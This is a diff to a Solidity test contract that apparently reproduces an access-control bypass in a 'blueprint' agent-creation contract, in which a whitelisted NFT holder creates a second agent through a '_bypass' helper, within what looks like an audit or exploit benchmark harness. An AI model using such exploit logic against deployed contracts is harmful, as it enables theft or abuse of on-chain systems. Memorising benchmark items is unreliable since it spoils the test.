@@ -5,33 +5,40 @@ import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
 contract Exploit_96_L03_r1 is ExhibitHarness {
+    address internal attacker;
+    MockERC721 internal nft;
+
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_admin_action", 1);
 
-        address attacker = address(0xBEEF);
+        attacker = address(0xB0B);
         _attacker(attacker);
 
-        MockERC721 nft = new MockERC721();
+        nft = new MockERC721();
         blueprint.setNFTContractAddress(address(nft));
         nft.mint(attacker, 1);
+        nft.mint(attacker, 2);
+        blueprint.addWhitelistAddress(attacker);
 
-        bytes32 pid = keccak256("nonwhitelisted_pid");
-        bytes memory data = abi.encodeWithSignature(
-            "createAgentWithNFT(bytes32,string,address,string,uint256)",
-            pid,
-            "proposal",
-            address(0),
-            "server",
-            1
-        );
+        bytes32 p1 = bytes32(uint256(0x1001));
+        bytes32 p2 = bytes32(uint256(0x1002));
+        string memory prop = "proposal";
+        string memory url = "https://example.com";
 
         vm.prank(attacker);
-        bool ok = _bypass("nonWhitelistedCreatesAgent", address(blueprint), data);
-        assertTrue(ok, "bypass failed");
+        blueprint.createAgentWithNFT(p1, prop, address(0), url, 1);
 
-        assertEq(uint256(blueprint.nftTokenIdMap(1)), 2, "nft not marked pickup");
-        assertEq(uint256(blueprint.whitelistUsers(attacker)), 0, "attacker was whitelisted");
-        assertTrue(blueprint.getLatestDeploymentRequestID(attacker) != bytes32(0), "no deployment request");
+        bytes memory data = abi.encodeWithSignature(
+            "createAgentWithWhitelistUsers(bytes32,string,address,string,uint256)",
+            p2,
+            prop,
+            address(0),
+            url,
+            2
+        );
+
+        bool ok = _bypass("whitelistedSecondAgentAfterNFT", address(blueprint), data);
+        assertTrue(ok, "bypass failed");
+        assertEq(blueprint.totalDeploymentRequest(), 2, "expected two agents");
     }
 }
